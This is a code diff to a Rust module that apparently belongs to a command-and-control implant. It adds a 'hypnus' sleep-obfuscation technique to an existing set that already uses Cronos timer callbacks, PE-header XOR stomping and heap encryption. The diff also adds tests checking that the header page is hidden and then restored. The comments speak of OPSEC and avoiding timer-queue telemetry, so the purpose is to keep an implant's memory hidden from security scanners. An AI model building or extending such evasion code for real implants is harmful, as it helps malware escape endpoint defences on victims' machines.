@@ -13,6 +13,9 @@
 //! | 0     | [`SLEEP_TECHNIQUE_NONE`]      | Plain sleep, no obfuscation                      |
 //! | 1     | [`SLEEP_TECHNIQUE_CRONOS`]    | Timer-callback PE stomp + XOR                    |
 //! | 2     | [`SLEEP_TECHNIQUE_HEAP_ENC`]  | Cronos + heap block XOR encryption at rest       |
+//! | 3     | [`SLEEP_TECHNIQUE_HARDENED`]  | Cronos + header NOACCESS (default)               |
+//! | 4     | [`SLEEP_TECHNIQUE_EVENT`]     | Event-based PE-header obfuscation                |
+//! | 5     | [`SLEEP_TECHNIQUE_HYPNUS`]    | Upstream hypnus timer sleep, header page only    |
 //!
 //! # Windows implementation notes
 //!
@@ -61,6 +64,10 @@ mod cronos;
 #[allow(unsafe_code)]
 mod event_sleep;
 
+#[cfg(windows)]
+#[allow(unsafe_code)]
+mod hypnus_sleep;
+
 /// Technique identifier: plain sleep, no obfuscation.
 pub const SLEEP_TECHNIQUE_NONE: u32 = 0;
 
@@ -105,6 +112,15 @@ pub const SLEEP_TECHNIQUE_HARDENED: u32 = 3;
 /// runtimes and avoids the timer-queue telemetry associated with Cronos.
 pub const SLEEP_TECHNIQUE_EVENT: u32 = 4;
 
+/// Technique identifier: upstream `hypnus` 0.2.0 timer sleep over the PE
+/// header page.
+///
+/// Experimental and non-default. This only protects the module's first page;
+/// it does not encrypt `.rdata`, `.text`, heap or other process data. Upstream
+/// sleeps in whole seconds, so sub-second requests are rounded up. Any setup
+/// or restore failure falls back to a plain sleep.
+pub const SLEEP_TECHNIQUE_HYPNUS: u32 = 5;
+
 /// Maximum single obfuscated sleep window in milliseconds (WS-F7 OPSEC).
 ///
 /// Long sleeps (e.g. working-hours waits) are split into bounded windows so
@@ -139,6 +155,18 @@ pub async fn obfuscated_sleep(duration_ms: u64, technique: u32) {
 }
 
 async fn sleep_window(duration_ms: u64, technique: u32) {
+    #[cfg(windows)]
+    if technique == SLEEP_TECHNIQUE_HYPNUS {
+        use tracing::warn;
+        match tokio::task::spawn_blocking(move || hypnus_sleep::hypnus_sleep(duration_ms)).await {
+            Ok(Ok(())) => return,
+            Ok(Err(e)) => {
+                warn!("hypnus sleep obfuscation failed ({e}); falling back to plain sleep")
+            }
+            Err(_) => warn!("hypnus sleep task panicked; falling back to plain sleep"),
+        }
+    }
+
     #[cfg(windows)]
     if technique == SLEEP_TECHNIQUE_EVENT {
         use tracing::warn;
@@ -255,6 +283,9 @@ mod tests {
         assert_ne!(SLEEP_TECHNIQUE_NONE, SLEEP_TECHNIQUE_HEAP_ENC);
         assert_ne!(SLEEP_TECHNIQUE_CRONOS, SLEEP_TECHNIQUE_HEAP_ENC);
         assert_ne!(SLEEP_TECHNIQUE_HARDENED, SLEEP_TECHNIQUE_HEAP_ENC);
+        assert_ne!(SLEEP_TECHNIQUE_HYPNUS, SLEEP_TECHNIQUE_HARDENED);
+        assert_ne!(SLEEP_TECHNIQUE_HYPNUS, SLEEP_TECHNIQUE_EVENT);
+        assert_ne!(SLEEP_TECHNIQUE_HYPNUS, SLEEP_TECHNIQUE_NONE);
     }
 
     /// On non-Windows, [`SLEEP_TECHNIQUE_HEAP_ENC`] must fall back to plain
@@ -326,6 +357,65 @@ mod tests {
         assert_eq!(magic_before, magic_after, "hardened sleep must restore the PE header");
     }
 
+    /// 新 sleep 技术必须直接通过上游 hypnus 跑通，而不是悄悄回退到普通睡眠。
+    #[cfg(windows)]
+    #[allow(unsafe_code)]
+    #[test]
+    fn hypnus_sleep_direct_roundtrip_succeeds() {
+        use windows_sys::Win32::System::LibraryLoader::GetModuleHandleW;
+        use windows_sys::Win32::System::Memory::{MEMORY_BASIC_INFORMATION, VirtualQuery};
+
+        let base = unsafe { GetModuleHandleW(std::ptr::null()) } as *mut u8;
+        assert!(!base.is_null(), "module base must exist");
+        let mut before: MEMORY_BASIC_INFORMATION = unsafe { std::mem::zeroed() };
+        assert_ne!(
+            unsafe {
+                VirtualQuery(
+                    base.cast(),
+                    &mut before,
+                    std::mem::size_of::<MEMORY_BASIC_INFORMATION>(),
+                )
+            },
+            0,
+            "before VirtualQuery must succeed"
+        );
+        let before_bytes = unsafe { std::slice::from_raw_parts(base, 0x1000) }.to_vec();
+        let started = std::time::Instant::now();
+        hypnus_sleep::hypnus_sleep(1000).expect("upstream hypnus sleep should succeed");
+        let elapsed = started.elapsed();
+        assert!(
+            elapsed >= std::time::Duration::from_millis(900),
+            "hypnus returned too early: {elapsed:?}"
+        );
+        let after_bytes = unsafe { std::slice::from_raw_parts(base, 0x1000) };
+        assert_eq!(before_bytes.as_slice(), after_bytes, "PE header page bytes changed");
+        let mut after: MEMORY_BASIC_INFORMATION = unsafe { std::mem::zeroed() };
+        assert_ne!(
+            unsafe {
+                VirtualQuery(
+                    base.cast(),
+                    &mut after,
+                    std::mem::size_of::<MEMORY_BASIC_INFORMATION>(),
+                )
+            },
+            0,
+            "after VirtualQuery must succeed"
+        );
+        assert_eq!(before.Protect, after.Protect, "PE header protection changed");
+    }
+
+    /// 新睡眠模式在真实 Tokio 多线程 runtime + spawn_blocking 路径上必须正常返回。
+    #[cfg(windows)]
+    #[tokio::test(flavor = "multi_thread", worker_threads = 4)]
+    async fn hypnus_sleep_is_safe_in_multi_thread_runtime() {
+        let start = std::time::Instant::now();
+        obfuscated_sleep(1000, SLEEP_TECHNIQUE_HYPNUS).await;
+        assert!(
+            start.elapsed() >= std::time::Duration::from_millis(900),
+            "hypnus sleep in multi-thread runtime completed too early"
+        );
+    }
+
     /// On non-Windows, [`SLEEP_TECHNIQUE_CRONOS`] must fall back to plain
     /// sleep and still respect the requested duration.
     #[cfg(not(windows))]
@@ -386,6 +476,15 @@ mod tests {
         obfuscated_sleep(50, SLEEP_TECHNIQUE_HEAP_ENC).await;
         let ms = start.elapsed().as_millis();
         assert!(ms >= 50, "HeapEnc sleep in multi-thread runtime completed too early: {ms} ms");
+    }
+
+    /// 非 Windows 上 hypnus 模式必须退回普通睡眠并满足请求时间。
+    #[cfg(not(windows))]
+    #[tokio::test]
+    async fn hypnus_falls_back_on_non_windows() {
+        let start = std::time::Instant::now();
+        obfuscated_sleep(50, SLEEP_TECHNIQUE_HYPNUS).await;
+        assert!(start.elapsed().as_millis() >= 50, "hypnus fallback sleep completed too early");
     }
 
     /// When the Tokio runtime has more than one worker, the number of workers
